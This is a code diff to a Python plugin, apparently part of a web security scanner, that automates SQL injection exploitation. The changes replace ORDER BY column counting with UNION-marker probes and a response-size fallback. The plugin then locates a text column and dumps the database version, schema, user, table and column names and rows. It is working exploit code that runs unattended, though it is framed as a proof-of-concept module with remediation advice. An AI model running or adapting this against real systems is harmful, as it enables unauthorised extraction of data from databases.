@@ -2,15 +2,15 @@
 
 Two break signals are accepted: a database error, or a structural change that a
 closing payload reverses. The second matters because plenty of PHP endpoints
-swallow the driver error and only return a shorter page or a 500.
-
-Spaces are encoded as %20 rather than +, because this class of endpoint does not
-decode + back into a space, which silently breaks every comment. Three comment
+swallow the driver error and only return a shorter page or a 500. Three comment
 shapes are tried in turn, since a single one does not work everywhere.
 
-The chain then runs unattended: count the columns with ORDER BY, build a UNION
-that renders, find the column that takes text, then pull version, schema name,
-user, table names, column names and a few rows. Every exit writes a trace to
+The column count is found with a UNION that prints a marker in every position,
+because ORDER BY stops being a signal when the app swallows the error and still
+answers 200. A size comparison is only the fallback when no column takes text.
+
+Then the readable column is located, and version, schema name, user, table names,
+column names and a few rows are pulled. Every exit writes a trace to
 sqli-break.txt so a failed run can be read instead of guessed at.
 
 The endpoint list is only a hint: when the crawl produced nothing, the target URL
@@ -124,7 +124,7 @@ class SqliDump(PocPlugin):
     id = "poc.sqli_dump"
     name = "SQL injection (extraction)"
     description = "Confirms the break, then reads version, schema, tables and rows."
-    version = "1.3.0"
+    version = "1.4.0"
     order = 42
     needs = ("crawl",)
 
@@ -141,7 +141,7 @@ class SqliDump(PocPlugin):
                 continue
             name, quote_char, base, mode, comment = found
             try:
-                self._exploit(ctx, url, name, quote_char, base, mode, comment)
+                self._exploit(ctx, url, name, quote_char, base, mode, comment, diag)
             finally:
                 _artifact(ctx, "sqli-break.txt", "\n".join(diag))
             return
@@ -222,23 +222,37 @@ class SqliDump(PocPlugin):
                    f"SELECT{SPACE}{select}{comment}")
         return _rebuild(url, name, payload)
 
-    def _columns(self, ctx: PocContext, url: str, name: str, original: str,
-                 quote_char: str, base, mode: str, comment: str) -> int:
-        width = 0
+    def _width(self, ctx: PocContext, url: str, name: str, original: str,
+               quote_char: str, comment: str, diag: list) -> int:
+        cell = f"0x{SEP.encode().hex()}"
+
         for count in range(1, MAX_COLUMNS + 1):
-            probe = ctx.http.get(
-                _rebuild(url, name,
-                         f"{original}{quote_char}{SPACE}ORDER BY {count}{comment}"))
+            cells = [cell] * count
+            probe = ctx.http.get(self._union(url, name, original, quote_char,
+                                             ",".join(cells), comment))
             if probe is None or probe.error or probe.blocked:
-                break
-            if mode == "error":
-                good = not _marker(probe.text) and not ctx.is_soft(probe)
-            else:
-                good = _restored(base, probe)
-            if not good:
-                break
-            width = count
-        return width
+                continue
+            if SEP in probe.text:
+                diag.append("width " + str(count) + " by marker")
+                return count
+
+        false_res = ctx.http.get(
+            _rebuild(url, name, f"{original}{quote_char}{SPACE}AND 1=2{comment}"))
+        if false_res is None or false_res.error or false_res.blocked:
+            return 0
+        empty_size = _size(false_res)
+
+        for count in range(1, MAX_COLUMNS + 1):
+            cells = ["NULL"] * count
+            probe = ctx.http.get(self._union(url, name, original, quote_char,
+                                             ",".join(cells), comment))
+            if probe is None or probe.error or probe.blocked:
+                continue
+            if abs(_size(probe) - empty_size) > max(20, empty_size * 0.05):
+                diag.append("width " + str(count) + " by size")
+                return count
+        diag.append("width unknown")
+        return 0
 
     def _text_column(self, ctx: PocContext, url: str, name: str,
                      original: str, quote_char: str, width: int,
@@ -268,10 +282,9 @@ class SqliDump(PocPlugin):
         return values[0] if values else ""
 
     def _exploit(self, ctx: PocContext, url: str, name: str, quote_char: str,
-                 base, mode: str, comment: str) -> None:
+                 base, mode: str, comment: str, diag: list) -> None:
         original = _value(url, name)
-        width = self._columns(ctx, url, name, original, quote_char, base, mode,
-                              comment)
+        width = self._width(ctx, url, name, original, quote_char, comment, diag)
         if not width:
             ctx.emit(
                 title=f"SQL injection in '{name}' but column count failed",
@@ -279,7 +292,7 @@ class SqliDump(PocPlugin):
                 category="poc.sqli", url=url, method="GET",
                 evidence=ctx.evidence_block(base, base),
                 description=f"Parameter '{name}' breaks with a quote ({mode} "
-                            f"signal) but ORDER BY found no column count.",
+                            f"signal) but no column count could be established.",
                 impact="The parameter reaches the query; extraction needs a "
                        "manual column count.",
                 remediation="Use prepared statements.",
@@ -288,6 +301,7 @@ class SqliDump(PocPlugin):
 
         index = self._text_column(ctx, url, name, original, quote_char, width,
                                   comment)
+        diag.append("width " + str(width) + " text-col " + str(index))
         if index < 0:
             ctx.emit(
                 title=f"SQL injection in '{name}', UNION renders but no text column",
